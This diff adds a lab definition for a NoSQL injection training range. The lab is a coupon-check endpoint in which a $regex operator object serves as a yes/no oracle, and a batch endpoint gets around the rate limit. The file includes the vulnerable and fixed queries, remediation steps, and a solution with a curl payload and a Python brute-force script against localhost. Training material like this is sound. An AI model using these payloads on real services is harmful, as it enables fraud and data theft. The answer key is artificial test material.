@@ -1,0 +1,93 @@
+# REST-07: One batch, many guesses. Lab data for the NoSQLi Range academy.
+id: REST-07
+order: 29
+title: One batch, many guesses
+category: rest-api
+technique: boolean
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Advanced
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related: [CWE-307]
+summary: The coupon check answers valid or not for an operator object; the batch endpoint runs fifty checks as one call.
+scenario: >-
+  Before checkout the app checks a coupon with POST /api/v2/coupons/validate ({"valid": true|false}), at most 20
+  times a minute per account. POST /api/v2/batch runs up to 50 API calls in one request and counts as one call.
+  NexaMart2 staff have an internal 40% coupon whose code starts with NM2STAFF- followed by six characters from
+  ABCDEFGHJKLMNPQRSTUVWXYZ23456789.
+objective: Recover the staff coupon's full code and have the coupon check confirm it.
+application:
+  feature: Coupon check and batch calls (app API v2)
+  route: POST /api/v2/batch (sub-requests to POST /coupons/validate)
+  vulnerable_parameter: code (JSON body of each coupon check)
+  other_parameters: [requests]
+  query_context: JSON value used as the filter value of code; the answer (valid) is a boolean oracle
+  start: /developers
+query:
+  vulnerable: |-
+    db.coupons.findOne({ code: { $regex: "^NM2STAFF-K" }, active: true })   // valid: true or false
+  secure: |-
+    db.coupons.findOne({ code: { $eq: "NM2STAFF-K" }, active: true })        // after a JSON schema check (string)
+learning_objectives:
+  - Turn a valid/invalid answer into a boolean oracle with $regex.
+  - Use an API batch endpoint to fit many guesses into one request.
+prerequisites:
+  - BOOL-01 helps.
+accounts:
+  - {username: jordan.blake@example.net, password: Jordan-Shops-2026, role: Customer (you)}
+completion:
+  rule: target_documents_returned
+  condition: The coupon check confirmed the staff coupon's exact code for a customer.
+  evidence: The shop reports a coupon's id only when the exact code was sent (a pattern confirms nothing); the validator compares it with the staff coupon.
+reset:
+  procedure: Rebuilds nm2_lab_rest07 with a new random staff coupon code. Your progress is kept.
+  scope: [mongodb]
+secure_implementation:
+  reference: services/shop/src/features/api.js (region NM2:REST-07 secure, validateCoupon)
+  summary: A JSON schema requires code to be a string of 3 to 40 characters, compared with $eq; batches run the same check.
+code:
+  region: NM2:REST-07
+  vulnerable: services/shop/src/vulnerable/rest07-coupon-validate.js
+  secure: services/shop/src/features/api.js
+source_to_sink:
+  - "Source: code in the body of each POST /coupons/validate sub-request of POST /api/v2/batch."
+  - "Sink: db.coupons.findOne({ code, active: true })."
+  - "Observed: valid true or false in each sub-response; a confirmed exact code."
+root_cause: The coupon check trusts the JSON type of code, so a $regex object asks a yes/no question about every coupon.
+remediation:
+  - Validate the body (code is a string) and compare with $eq.
+  - Count each sub-request of a batch against allowances, not the batch as one call.
+hints:
+  - 'What does the check say for {"code": {"$regex": "^NM2STAFF-"}}?'
+  - Twenty checks a minute is slow for 6 characters of 32 possibilities. Read /batch in the OpenAPI document.
+  - One batch can ask about every candidate for the next character.
+solution:
+  walkthrough:
+    - text: 'Sign in as Jordan Blake in the browser where you launched the lab, copy the Cookie header of any NexaMart2 request into $C, and confirm the oracle:'
+      code: |-
+        curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"code": {"$regex": "^NM2STAFF-"}}' \
+          http://127.0.0.1:8680/api/v2/coupons/validate
+    - text: 'One batch asks about all 32 candidates for the next character (one sub-request each):'
+      code: |-
+        {"requests": [
+          {"id": "A", "method": "POST", "path": "/coupons/validate", "body": {"code": {"$regex": "^NM2STAFF-A"}}},
+          {"id": "B", "method": "POST", "path": "/coupons/validate", "body": {"code": {"$regex": "^NM2STAFF-B"}}},
+          …
+        ]}
+    - text: 'Six batches recover the code. A small script:'
+      code: |-
+        import requests
+        s = requests.Session(); s.headers["Cookie"] = "<paste $C>"
+        A = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789"
+        code = "NM2STAFF-"
+        for _ in range(6):
+            reqs = [{"id": c, "method": "POST", "path": "/coupons/validate", "body": {"code": {"$regex": "^" + code + c}}} for c in A]
+            out = s.post("http://127.0.0.1:8680/api/v2/batch", json={"requests": reqs}).json()["responses"]
+            code += next(r["id"] for r in out if r["body"].get("valid"))
+        print(code, s.post("http://127.0.0.1:8680/api/v2/coupons/validate", json={"code": code}).json())
+    - text: The last call sends the exact code, the check confirms it ("valid" true) and the lab is solved. In the secure build every sub-request gets 400.
+database_notes: An anchored $regex (^…) asks "does a code start with this?"; with 32 candidates per position a batch of 32 answers one position.
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-07-vulnerable]
